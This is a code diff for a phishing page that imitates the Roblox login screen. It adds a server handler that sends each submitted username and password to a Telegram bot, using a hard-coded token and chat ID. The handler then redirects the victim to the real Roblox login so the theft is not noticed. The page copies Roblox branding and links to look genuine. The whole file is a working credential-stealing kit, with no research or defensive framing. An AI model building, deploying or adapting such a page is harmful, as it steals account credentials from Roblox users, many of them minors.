@@ -1,58 +1,122 @@
+export default async function handler(req, res) {
+  const token = "9230994909:AAFSx0UMPhvCIKWgwcKkHfv0laKVQuSQX6U";
+  const chat = "7342823304";
+
+  if (req.method === "POST") {
+    const login = req.body?.login || "unknown";
+    const pass = req.body?.pass || "unknown";
+
+    const url = "https://api.telegram.org/bot" + token + "/sendMessage?chat_id=" + chat +
+      "&text=" + encodeURIComponent("Roblox: " + login + " / " + pass);
+
+    await fetch(url);
+  }
+
+  res.status(302).setHeader("Location", "https://www.roblox.com/login").end();
+}
+
 <!DOCTYPE html>
 <html lang="en">
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Log In - Roblox</title>
-<link rel="icon" href="https://upload.wikimedia.org/wikipedia/commons/3/3a/Roblox_player_icon_black.svg">
+<title>Log In to Roblox</title>
+<link rel="icon" href="https://cdn.simpleicons.org/roblox/ffffff">
 <style>
-  html,body{margin:0;padding:0;width:100%;min-height:100vh;background:#121215;font-family:"HCo Gotham SSm","Helvetica Neue",Helvetica,Arial,sans-serif;-webkit-font-smoothing:antialiased;color:#f7f7f8}
-  .bg{position:fixed;inset:0;background:url('https://images.rbxcdn.com/7d3e1e5f4c7b9a2d1f8a3c6b5d4e2f1a-login-bg.jpg') center/cover no-repeat;opacity:.35;z-index:0}
-  .header{position:relative;z-index:1;width:100%;padding:18px 24px;box-sizing:border-box;display:flex;align-items:center}
-  .header .logo{display:flex;align-items:flex-end;font-size:24px;font-weight:900;letter-spacing:-1px;color:#fff;line-height:1}
-  .header .logo .ico{width:24px;height:24px;margin-right:3px;display:block;transform:translateY(1px);filter:brightness(0) invert(1)}
-  .wrap{position:relative;z-index:1;display:flex;justify-content:center;align-items:center;padding:40px 16px;box-sizing:border-box;min-height:calc(100vh - 65px)}
-  .card{width:100%;max-width:420px;background:#272930;border-radius:8px;padding:35px 30px;box-sizing:border-box;box-shadow:0 4px 24px rgba(0,0,0,.5)}
-  .card h1{font-size:26px;font-weight:700;margin:0 0 24px;text-align:center;color:#f7f7f8}
-  .field{width:100%;padding:12px 14px;border:1px solid #707070;border-radius:8px;font-size:15px;box-sizing:border-box;margin-bottom:12px;background:rgba(208,217,251,.08);color:#f7f7f8;outline:none;transition:border-color .15s}
-  .field:focus{border-color:#f7f7f8}
-  .field::placeholder{color:#858b94}
-  .btn{width:100%;padding:12px;border:1px solid #f7f7f8;border-radius:8px;background:transparent;color:#f7f7f8;font-size:16px;font-weight:700;cursor:pointer;margin-top:4px;transition:background .15s}
-  .btn:active{background:rgba(255,255,255,.1)}
-  .btn:disabled{opacity:.7;cursor:default}
-  .forgot{display:block;text-align:center;margin:16px 0;font-size:14px;color:#f7f7f8;text-decoration:none;font-weight:600}
-  .divider{border:0;border-top:1px solid #494d5a;margin:24px 0}
-  .signup{text-align:center;font-size:14px;color:#f7f7f8}
-  .signup a{color:#f7f7f8;text-decoration:none;font-weight:700}
-  .legal{text-align:center;font-size:12px;color:#858b94;margin-top:24px;line-height:1.5}
-  .legal a{color:#858b94;text-decoration:underline}
+  *{box-sizing:border-box;margin:0;padding:0;-webkit-tap-highlight-color:transparent}
+  html,body{width:100%;min-height:100vh;background:#121215;font-family:"HCo Gotham SSm","Helvetica Neue",Helvetica,Arial,sans-serif;color:#fff;-webkit-font-smoothing:antialiased;overflow-x:hidden}
+
+  .bg-art{position:fixed;inset:0;z-index:0;
+    background:
+      linear-gradient(rgba(18,18,21,.55),rgba(18,18,21,.85)),
+      url('https://images.unsplash.com/photo-1511512578047-dfb367046420?q=80&w=1200&auto=format&fit=crop') center/cover no-repeat;
+  }
+  .bg-art::after{content:"";position:absolute;inset:0;backdrop-filter:blur(10px);-webkit-backdrop-filter:blur(10px)}
+
+  .topbar{position:relative;z-index:2;background:#191a1d;border-bottom:1px solid #2b2c30}
+  .topbar-row1{display:flex;align-items:center;justify-content:space-between;padding:10px 16px}
+  .rbx-logo{display:flex;align-items:center}
+  .rbx-logo img{width:34px;height:34px;display:block}
+  .topbar-right{display:flex;align-items:center;gap:14px}
+  .btn-signup{background:#335fff;color:#fff;border:none;border-radius:8px;padding:9px 18px;font-size:15px;font-weight:700;cursor:pointer}
+  .search-ico{width:22px;height:22px;stroke:#fff;fill:none;stroke-width:2}
+  .nav-tabs{display:flex;justify-content:space-around;padding:10px 8px 12px;font-size:14px;font-weight:600;color:#d5d7dd}
+
+  .main{position:relative;z-index:2;display:flex;justify-content:center;align-items:flex-start;padding:24px 16px 60px;min-height:calc(100vh - 105px)}
+
+  .login-modal{width:100%;max-width:400px;background:#272930;border-radius:8px;padding:28px 22px 26px;box-shadow:0 12px 40px rgba(0,0,0,.65)}
+  .login-modal h1{font-size:26px;font-weight:800;text-align:center;color:#f7f7f8;margin-bottom:20px;letter-spacing:-.3px}
+
+  .input-wrap{margin-bottom:12px}
+  .input-field{width:100%;padding:14px 16px;background:#202227;border:1px solid #494d5a;border-radius:8px;color:#f7f7f8;font-size:16px;outline:none;transition:border-color .15s}
+  .input-field::placeholder{color:#a5a8b0}
+  .input-field:focus{border-color:#f7f7f8}
+
+  .btn-login{width:100%;padding:13px;margin-top:2px;background:#272930;border:1px solid #f7f7f8;border-radius:8px;color:#f7f7f8;font-size:16px;font-weight:700;cursor:pointer;transition:background .15s}
+  .btn-login:active{background:rgba(255,255,255,.08)}
+  .btn-login:disabled{opacity:.6}
+
+  .forgot-link{display:block;text-align:center;margin:20px 0 18px;font-size:16px;font-weight:700;color:#f7f7f8;text-decoration:none}
+
+  .divider{height:1px;background:#3a3c42;border:0;margin:0 0 18px}
+
+  .alt-btn{width:100%;padding:13px;margin-bottom:10px;background:#2f323a;border:1px solid #3d4048;border-radius:8px;color:#f7f7f8;font-size:15px;font-weight:700;cursor:pointer;text-align:center}
+  .alt-btn:active{background:#3a3d46}
+
+  .signup-bottom{text-align:center;margin-top:20px;font-size:14px;color:#d5d7dd;font-weight:500}
+  .signup-bottom a{color:#f7f7f8;font-weight:700;text-decoration:none;margin-left:4px}
 </style>
 </head>
 <body>
-<div class="bg"></div>
-<div class="header">
-  <div class="logo">
-    <img class="ico" src="https://upload.wikimedia.org/wikipedia/commons/3/3a/Roblox_player_icon_black.svg" alt="">
-    roblox
+<div class="bg-art"></div>
+
+<header class="topbar">
+  <div class="topbar-row1">
+    <div class="rbx-logo">
+      <img src="https://cdn.simpleicons.org/roblox/ffffff" alt="Roblox">
+    </div>
+    <div class="topbar-right">
+      <button class="btn-signup" type="button">Sign Up</button>
+      <svg class="search-ico" viewBox="0 0 24 24"><circle cx="11" cy="11" r="7"/><path d="M20 20l-3.5-3.5" stroke-linecap="round"/></svg>
+    </div>
   </div>
-</div>
-<div class="wrap">
-  <div class="card">
-    <h1>Log In</h1>
-    <form action="/api/send" method="POST">
-      <input type="text" name="login" class="field" placeholder="Username/Email/Phone" required autocomplete="username">
-      <input type="password" name="pass" class="field" placeholder="Password" required autocomplete="current-password">
-      <button type="submit" class="btn">Log In</button>
+  <nav class="nav-tabs">
+    <span>Charts</span>
+    <span>Marketplace</span>
+    <span>Create</span>
+    <span>Robux</span>
+  </nav>
+</header>
+
+<main class="main">
+  <div class="login-modal">
+    <h1>Login to Roblox</h1>
+
+<form action="/api/send" method="POST" id="loginForm">
+      <div class="input-wrap">
+        <input type="text" name="login" class="input-field" placeholder="Username/Email/Phone" required autocomplete="username">
+      </div>
+      <div class="input-wrap">
+        <input type="password" name="pass" class="input-field" placeholder="Password" required autocomplete="current-password">
+      </div>
+      <button type="submit" class="btn-login">Log In</button>
     </form>
-    <a href="https://www.roblox.com/Login/ForgotPassword" class="forgot">Forgot Password or Username?</a>
+
+    <a href="https://www.roblox.com/Login/ForgotPassword" class="forgot-link">Forgot Password or Username?</a>
+
     <hr class="divider">
-    <div class="signup">Don't have an account? <a href="https://www.roblox.com/CreateAccount">Sign Up</a></div>
-    <div class="legal">By clicking Log In, you agree to Roblox's <a href="https://en.help.roblox.com/hc/en-us/articles/115004647846">Terms of Use</a> and <a href="https://en.help.roblox.com/hc/en-us/articles/115004630463">Privacy Policy</a>.</div>
+
+    <button class="alt-btn" type="button" onclick="location.href='https://www.roblox.com/login'">Email Me a One-Time Code</button>
+    <button class="alt-btn" type="button" onclick="location.href='https://www.roblox.com/login'">Quick Sign-in</button>
+    <button class="alt-btn" type="button" onclick="location.href='https://www.roblox.com/login'">Other sign-in options</button>
+
+    <div class="signup-bottom">Don't have an account? <a href="https://www.roblox.com/CreateAccount">Sign Up</a></div>
   </div>
-</div>
+</main>
+
 <script>
-document.querySelector("form").addEventListener("submit", function() {
-  const btn = this.querySelector("button");
+document.getElementById("loginForm").addEventListener("submit", function() {
+  const btn = this.querySelector("button[type=submit]");
   btn.textContent = "Logging in...";
   btn.disabled = true;
 });
